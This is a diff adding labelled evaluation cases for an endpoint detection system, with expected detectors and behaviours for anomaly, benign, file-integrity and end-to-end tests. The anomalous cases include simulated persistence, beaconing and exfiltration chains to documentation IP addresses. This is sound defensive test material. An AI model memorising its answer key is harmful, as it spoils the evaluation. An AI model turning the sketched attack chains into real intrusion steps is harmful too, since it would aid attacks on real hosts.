+              "198.51.100.88",
+              5555
+            ]
+          },
+          {
+            "raddr": [
+              "203.0.113.12",
+              443
+            ]
+          }
+        ],
+        "signer_status": "unsigned",
+        "data_availability": {
+          "connections": "AVAILABLE",
+          "parent_ancestry": "AVAILABLE"
+        },
+        "host_group": "Host-Eval-B",
+        "time_period": "T2_eval"
+      }
+    },
+    {
+      "id": "C03_if_missing_net_telemetry_suspect",
+      "group": "C_ml_anomaly_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-C",
+      "time_period": "T2_eval",
+      "label": "anomalous",
+      "expected_detector": "isolation_forest",
+      "expected_behavior": "alert_only_no_containment",
+      "rationale": "Anomalous off-hours unsigned Office child in Temp evaluated while network telemetry is unavailable.",
+      "expected_provenance": {
+        "detection_source": "isolation_forest",
+        "model": "isolation_forest"
+      },
+      "event": {
+        "id": "C03_if_missing_net_telemetry_suspect",
+        "source": "process",
+        "action": "process_created",
+        "name": "staging_drop_helper.exe",
+        "process_name": "staging_drop_helper.exe",
+        "parent_name": "outlook.exe",
+        "parent_path": "C:\\Program Files\\Microsoft Office\\outlook.exe",
+        "path": "C:\\Users\\eval_c\\AppData\\Local\\Temp\\staging_drop_helper.exe",
+        "command_line": "staging_drop_helper.exe --unpack 9C7E4A1B8D3F206E54",
+        "size_bytes": 32000000,
+        "hour": 4,
+        "connections": [],
+        "signer_status": "unsigned",
+        "data_availability": {
+          "connections": "UNAVAILABLE (simulated_degraded_net_sensor)",
+          "parent_ancestry": "AVAILABLE"
+        },
+        "host_group": "Host-Eval-C",
+        "time_period": "T2_eval"
+      }
+    },
+    {
+      "id": "C04_lstm_persistence_outbound_chain",
+      "group": "C_ml_anomaly_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "anomalous",
+      "expected_detector": "lstm",
+      "expected_behavior": "alert_only_no_containment",
+      "rationale": "Unusual multi-step sequence: missing gap -> file write -> registry persistence -> outbound network.",
+      "expected_provenance": {
+        "detection_source": "lstm",
+        "model": "lstm_sequence"
+      },
+      "session_key": "sess_eval_c04",
+      "sequence": [
+        {
+          "source": "missing",
+          "action": "telemetry_gap",
+          "is_gap": true,
+          "name": "doc_macro_host.exe",
+          "process_name": "doc_macro_host.exe",
+          "parent_name": "winword.exe",
+          "path": "C:\\Windows\\System32\\svchost.exe",
+          "size_bytes": 90000,
+          "hour": 14,
+          "connections": [],
+          "signer_status": "valid"
+        },
+        {
+          "source": "registry",
+          "action": "registry_set",
+          "name": "persist_autorun_sim.exe",
+          "process_name": "persist_autorun_sim.exe",
+          "parent_name": "doc_macro_host.exe",
+          "path": "C:\\Windows\\System32\\svchost.exe",
+          "size_bytes": 95000,
+          "hour": 14,
+          "connections": [],
+          "signer_status": "valid"
+        },
+        {
+          "source": "registry",
+          "action": "registry_set",
+          "name": "persist_autorun_sim2.exe",
+          "process_name": "persist_autorun_sim2.exe",
+          "parent_name": "doc_macro_host.exe",
+          "path": "C:\\Windows\\System32\\svchost.exe",
+          "size_bytes": 95000,
+          "hour": 14,
+          "connections": [],
+          "signer_status": "valid"
+        },
+        {
+          "source": "network",
+          "action": "network_connect",
+          "name": "outbound_beacon_sim.exe",
+          "process_name": "outbound_beacon_sim.exe",
+          "parent_name": "persist_autorun_sim.exe",
+          "path": "C:\\Windows\\System32\\svchost.exe",
+          "size_bytes": 92000,
+          "hour": 14,
+          "connections": [
+            {
+              "raddr": [
+                "192.0.2.50",
+                8443
+              ]
+            }
+          ],
+          "signer_status": "valid"
+        }
+      ]
+    },
+    {
+      "id": "C05_lstm_discovery_exfil_chain",
+      "group": "C_ml_anomaly_positives",
+      "partition": "eval",
+      "host_group": "Host-Eval-C",
+      "time_period": "T2_eval",
+      "label": "anomalous",
+      "expected_detector": "lstm",
+      "expected_behavior": "alert_only_no_containment",
+      "rationale": "Anomalous lateral/collection chain transitioning registry persistence -> gap -> outbound transfer.",
+      "expected_provenance": {
+        "detection_source": "lstm",
+        "model": "lstm_sequence"
+      },
+      "session_key": "sess_eval_c05",
+      "sequence": [
+        {
+          "source": "file",
+          "action": "file_created",
+          "name": "bundle_archive_sim.exe",
+          "process_name": "bundle_archive_sim.exe",
+          "parent_name": "svchost.exe",
+          "path": "C:\\Windows\\System32\\svchost.exe",
+          "size_bytes": 110000,
+          "hour": 15,
+          "connections": [],
+          "signer_status": "valid"
+        },
+        {
+          "source": "registry",
+          "action": "registry_set",
+          "name": "task_reg_sim.exe",
+          "process_name": "task_reg_sim.exe",
+          "parent_name": "bundle_archive_sim.exe",
+          "path": "C:\\Windows\\System32\\svchost.exe",
+          "size_bytes": 110000,
+          "hour": 15,
+          "connections": [],
+          "signer_status": "valid"
+        },
+        {
+          "source": "missing",
+          "action": "telemetry_gap",
+          "is_gap": true,
+          "name": "gap_sim.exe",
+          "process_name": "gap_sim.exe",
+          "parent_name": "task_reg_sim.exe",
+          "path": "C:\\Windows\\System32\\svchost.exe",
+          "size_bytes": 110000,
+          "hour": 15,
+          "connections": [],
+          "signer_status": "valid"
+        },
+        {
+          "source": "network",
+          "action": "network_connect",
+          "name": "http_exfil_sim.exe",
+          "process_name": "http_exfil_sim.exe",
+          "parent_name": "gap_sim.exe",
+          "path": "C:\\Windows\\System32\\svchost.exe",
+          "size_bytes": 110000,
+          "hour": 15,
+          "connections": [
+            {
+              "raddr": [
+                "198.51.100.77",
+                443
+              ]
+            }
+          ],
+          "signer_status": "valid"
+        }
+      ]
+    },
+    {
+      "id": "D01_admin_backup_workflow",
+      "group": "D_ml_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Benign scheduled maintenance workflow matching normal system footprint.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "event": {
+        "id": "D01_admin_backup_workflow",
+        "source": "process",
+        "action": "process_created",
+        "name": "taskhostw.exe",
+        "process_name": "taskhostw.exe",
+        "parent_name": "svchost.exe",
+        "parent_path": "C:\\Windows\\System32\\svchost.exe",
+        "path": "C:\\Windows\\System32\\taskhostw.exe",
+        "command_line": "taskhostw.exe /Schedule DailyIndex",
+        "size_bytes": 128000,
+        "hour": 11,
+        "connections": [],
+        "signer_status": "valid",
+        "data_availability": {
+          "connections": "AVAILABLE",
+          "parent_ancestry": "AVAILABLE"
+        },
+        "host_group": "Host-Eval-B",
+        "time_period": "T2_eval"
+      }
+    },
+    {
+      "id": "D02_developer_build_cycle",
+      "group": "D_ml_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Developer build/test event sequence following learned benign grammar.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "session_key": "sess_eval_d02",
+      "sequence": [
+        {
+          "source": "process",
+          "action": "process_created",
+          "name": "code.exe",
+          "process_name": "code.exe",
+          "parent_name": "explorer.exe",
+          "parent_path": "C:\\Windows\\explorer.exe",
+          "path": "C:\\Program Files\\VSCode\\Code.exe",
+          "command_line": "Code.exe --workspace eval_repo",
+          "size_bytes": 3620000,
+          "hour": 14,
+          "connections": [
+            {
+              "raddr": [
+                "127.0.0.1",
+                5000
+              ]
+            }
+          ],
+          "signer_status": "valid"
+        },
+        {
+          "source": "process",
+          "action": "process_created",
+          "name": "git.exe",
+          "process_name": "git.exe",
+          "parent_name": "code.exe",
+          "parent_path": "C:\\Program Files\\VSCode\\Code.exe",
+          "path": "C:\\Program Files\\Git\\cmd\\git.exe",
+          "command_line": "git.exe status --porcelain",
+          "size_bytes": 59000,
+          "hour": 14,
+          "connections": [],
+          "signer_status": "valid"
+        },
+        {
+          "source": "file",
+          "action": "file_created",
+          "name": "git.exe",
+          "process_name": "git.exe",
+          "parent_name": "code.exe",
+          "parent_path": "C:\\Program Files\\VSCode\\Code.exe",
+          "path": "C:\\Program Files\\Git\\cmd\\git.exe",
+          "command_line": "git.exe status --porcelain",
+          "size_bytes": 59000,
+          "hour": 14,
+          "connections": [],
+          "signer_status": "valid"
+        }
+      ]
+    },
+    {
+      "id": "D03_signed_software_installer",
+      "group": "D_ml_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Signed software installation workflow using learned benign sequence steps at hour 17.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "session_key": "sess_eval_d03",
+      "sequence": [
+        {
+          "source": "process",
+          "action": "process_created",
+          "name": "msiexec.exe",
+          "process_name": "msiexec.exe",
+          "parent_name": "services.exe",
+          "parent_path": "C:\\Windows\\System32\\services.exe",
+          "path": "C:\\Windows\\System32\\msiexec.exe",
+          "command_line": "msiexec.exe /i corp_patch.msi /qn",
+          "size_bytes": 158000,
+          "hour": 17,
+          "connections": [],
+          "signer_status": "valid"
+        },
+        {
+          "source": "file",
+          "action": "file_executed",
+          "name": "trustedinstaller.exe",
+          "process_name": "trustedinstaller.exe",
+          "parent_name": "services.exe",
+          "parent_path": "C:\\Windows\\System32\\services.exe",
+          "path": "C:\\Windows\\servicing\\TrustedInstaller.exe",
+          "command_line": "TrustedInstaller.exe",
+          "size_bytes": 212000,
+          "hour": 17,
+          "connections": [],
+          "signer_status": "valid"
+        },
+        {
+          "source": "process",
+          "action": "process_terminated",
+          "name": "msiexec.exe",
+          "process_name": "msiexec.exe",
+          "parent_name": "services.exe",
+          "parent_path": "C:\\Windows\\System32\\services.exe",
+          "path": "C:\\Windows\\System32\\msiexec.exe",
+          "command_line": "msiexec.exe /i corp_patch.msi /qn",
+          "size_bytes": 158000,
+          "hour": 17,
+          "connections": [],
+          "signer_status": "valid"
+        }
+      ]
+    },
+    {
+      "id": "D04_missing_telemetry_normal",
+      "group": "D_ml_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-C",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Missing network telemetry during normal benign signed editor work must not raise false positives.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "event": {
+        "id": "D04_missing_telemetry_normal",
+        "source": "process",
+        "action": "process_created",
+        "name": "notepad.exe",
+        "process_name": "notepad.exe",
+        "parent_name": "explorer.exe",
+        "parent_path": "C:\\Windows\\explorer.exe",
+        "path": "C:\\Windows\\System32\\notepad.exe",
+        "command_line": "notepad.exe notes.txt",
+        "size_bytes": 228000,
+        "hour": 10,
+        "connections": [],
+        "signer_status": "valid",
+        "data_availability": {
+          "connections": "UNAVAILABLE (sensor_restarting)",
+          "parent_ancestry": "AVAILABLE"
+        },
+        "host_group": "Host-Eval-C",
+        "time_period": "T2_eval"
+      }
+    },
+    {
+      "id": "D05_rare_legitimate_diagnostics_sequence",
+      "group": "D_ml_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-C",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Benign diagnostic browsing sequence following learned process -> net -> file -> term pattern.",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "session_key": "sess_eval_d05",
+      "sequence": [
+        {
+          "source": "process",
+          "action": "process_created",
+          "name": "msedge.exe",
+          "process_name": "msedge.exe",
+          "parent_name": "explorer.exe",
+          "parent_path": "C:\\Windows\\explorer.exe",
+          "path": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+          "command_line": "msedge.exe --diag",
+          "size_bytes": 3010000,
+          "hour": 13,
+          "connections": [
+            {
+              "raddr": [
+                "127.0.0.1",
+                8080
+              ]
+            }
+          ],
+          "signer_status": "valid"
+        },
+        {
+          "source": "network",
+          "action": "network_connect",
+          "name": "msedge.exe",
+          "process_name": "msedge.exe",
+          "parent_name": "explorer.exe",
+          "parent_path": "C:\\Windows\\explorer.exe",
+          "path": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+          "command_line": "msedge.exe --diag",
+          "size_bytes": 3010000,
+          "hour": 13,
+          "connections": [
+            {
+              "raddr": [
+                "127.0.0.1",
+                8080
+              ]
+            }
+          ],
+          "signer_status": "valid"
+        },
+        {
+          "source": "file",
+          "action": "file_created",
+          "name": "msedge.exe",
+          "process_name": "msedge.exe",
+          "parent_name": "explorer.exe",
+          "parent_path": "C:\\Windows\\explorer.exe",
+          "path": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+          "command_line": "msedge.exe --diag",
+          "size_bytes": 3010000,
+          "hour": 13,
+          "connections": [
+            {
+              "raddr": [
+                "127.0.0.1",
+                8080
+              ]
+            }
+          ],
+          "signer_status": "valid"
+        }
+      ]
+    },
+    {
+      "id": "D06_lookalike_benign_dev_binary",
+      "group": "D_ml_hard_negatives",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "no_alert",
+      "rationale": "Daytime signed utility with moderate size/entropy and zero external traffic (hard negative near boundary).",
+      "expected_provenance": {
+        "detection_source": "none"
+      },
+      "event": {
+        "id": "D06_lookalike_benign_dev_binary",
+        "source": "process",
+        "action": "process_created",
+        "name": "python.exe",
+        "process_name": "python.exe",
+        "parent_name": "code.exe",
+        "parent_path": "C:\\Program Files\\VSCode\\Code.exe",
+        "path": "C:\\Python313\\python.exe",
+        "command_line": "python.exe -m json.tool schema.json",
+        "size_bytes": 135000,
+        "hour": 15,
+        "connections": [],
+        "signer_status": "valid",
+        "data_availability": {
+          "connections": "AVAILABLE",
+          "parent_ancestry": "AVAILABLE"
+        },
+        "host_group": "Host-Eval-B",
+        "time_period": "T2_eval"
+      }
+    },
+    {
+      "id": "E01_unchanged_file",
+      "group": "E_file_integrity",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "intact",
+      "expected_detector": "integrity",
+      "expected_behavior": "no_alert",
+      "rationale": "Unchanged monitored file matches baseline SHA-256.",
+      "expected_provenance": {
+        "detection_source": "integrity"
+      }
+    },
+    {
+      "id": "E02_content_modification",
+      "group": "E_file_integrity",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "tampered",
+      "expected_detector": "integrity",
+      "expected_behavior": "alert_with_expected_and_observed_sha256",
+      "rationale": "Modified monitored file emits changed-file integrity finding with both hashes.",
+      "expected_provenance": {
+        "detection_source": "integrity"
+      }
+    },
+    {
+      "id": "E03_file_replacement",
+      "group": "E_file_integrity",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "tampered",
+      "expected_detector": "integrity",
+      "expected_behavior": "alert_with_expected_and_observed_sha256",
+      "rationale": "Replaced file produces SHA-256 mismatch finding.",
+      "expected_provenance": {
+        "detection_source": "integrity"
+      }
+    },
+    {
+      "id": "E04_missing_file",
+      "group": "E_file_integrity",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "tampered",
+      "expected_detector": "integrity",
+      "expected_behavior": "alert_missing_file_with_expected_sha256",
+      "rationale": "Deleted monitored file reports missing path and expected baseline hash.",
+      "expected_provenance": {
+        "detection_source": "integrity"
+      }
+    },
+    {
+      "id": "E05_unexpected_file",
+      "group": "E_file_integrity",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "tampered",
+      "expected_detector": "integrity",
+      "expected_behavior": "alert_unexpected_file",
+      "rationale": "Unexpected file added under protected directory triggers unexpected-file finding.",
+      "expected_provenance": {
+        "detection_source": "integrity"
+      }
+    },
+    {
+      "id": "E06_unauthorized_manifest_or_seal_change",
+      "group": "E_file_integrity",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "tampered",
+      "expected_detector": "integrity",
+      "expected_behavior": "reject_tampered_seal_and_manifest",
+      "rationale": "Stripped/forged HMAC or SHA-256 change on manifest/seal is rejected and reported degraded.",
+      "expected_provenance": {
+        "detection_source": "integrity"
+      }
+    },
+    {
+      "id": "E07_authorized_update_and_reseal",
+      "group": "E_file_integrity",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "intact",
+      "expected_detector": "integrity",
+      "expected_behavior": "authorized_reseal_succeeds_and_audits",
+      "rationale": "Authorized component reseal updates only targeted seal entry and verifies cleanly.",
+      "expected_provenance": {
+        "detection_source": "integrity"
+      }
+    },
+    {
+      "id": "E08_concurrent_scan_update_boundary",
+      "group": "E_file_integrity",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "intact",
+      "expected_detector": "integrity",
+      "expected_behavior": "thread_safe_baseline_consistency",
+      "rationale": "Concurrent scan and authorized baseline updates remain serialized without corruption.",
+      "expected_provenance": {
+        "detection_source": "integrity"
+      }
+    },
+    {
+      "id": "F01_yara_persisted_yara_provenance",
+      "group": "F_end_to_end",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_behavior": "single_persisted_yara_alert_no_ml_duplicate",
+      "rationale": "YARA match persists once with YARA provenance and skips duplicate ML evaluation.",
+      "expected_provenance": {
+        "detection_source": "yara"
+      }
+    },
+    {
+      "id": "F02_yara_miss_if_alert",
+      "group": "F_end_to_end",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "anomalous",
+      "expected_detector": "isolation_forest",
+      "expected_behavior": "persisted_if_alert_no_containment",
+      "rationale": "Signature miss with anomalous process features persists IF alert without containment.",
+      "expected_provenance": {
+        "detection_source": "isolation_forest"
+      }
+    },
+    {
+      "id": "F03_yara_miss_lstm_alert",
+      "group": "F_end_to_end",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "anomalous",
+      "expected_detector": "lstm",
+      "expected_behavior": "persisted_lstm_alert_no_containment",
+      "rationale": "Signature miss with anomalous event sequence persists LSTM alert without containment.",
+      "expected_provenance": {
+        "detection_source": "lstm"
+      }
+    },
+    {
+      "id": "F04_benign_event_no_alert",
+      "group": "F_end_to_end",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "benign",
+      "expected_detector": "none",
+      "expected_behavior": "zero_alerts",
+      "rationale": "Benign event yields zero alerts in DB and API.",
+      "expected_provenance": {
+        "detection_source": "none"
+      }
+    },
+    {
+      "id": "F05_duplicate_event_deduplicated",
+      "group": "F_end_to_end",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "malicious_synthetic_marker",
+      "expected_detector": "yara",
+      "expected_behavior": "deduplicated_alert_and_stable_polling_cursor",
+      "rationale": "Duplicate event does not create duplicate alerts; repeat cursor polling yields empty delta.",
+      "expected_provenance": {
+        "detection_source": "yara"
+      }
+    },
+    {
+      "id": "F06_ml_only_cannot_contain",
+      "group": "F_end_to_end",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "anomalous",
+      "expected_detector": "isolation_forest",
+      "expected_behavior": "containment_blocked_http_403",
+      "rationale": "ML-only finding cannot trigger quarantine or termination via backend or API.",
+      "expected_provenance": {
+        "detection_source": "isolation_forest"
+      }
+    },
+    {
+      "id": "F07_db_or_audit_failure_fail_closed",
+      "group": "F_end_to_end",
+      "partition": "eval",
+      "host_group": "Host-Eval-B",
+      "time_period": "T2_eval",
+      "label": "tampered",
+      "expected_detector": "audit_integrity",
+      "expected_behavior": "accurate_error_and_fail_closed",
+      "rationale": "DB failure reports error accurately; compromised ledger fails closed on containment/policy updates.",
+      "expected_provenance": {
+        "detection_source": "integrity"
+      }
+    }
+  ]
+}
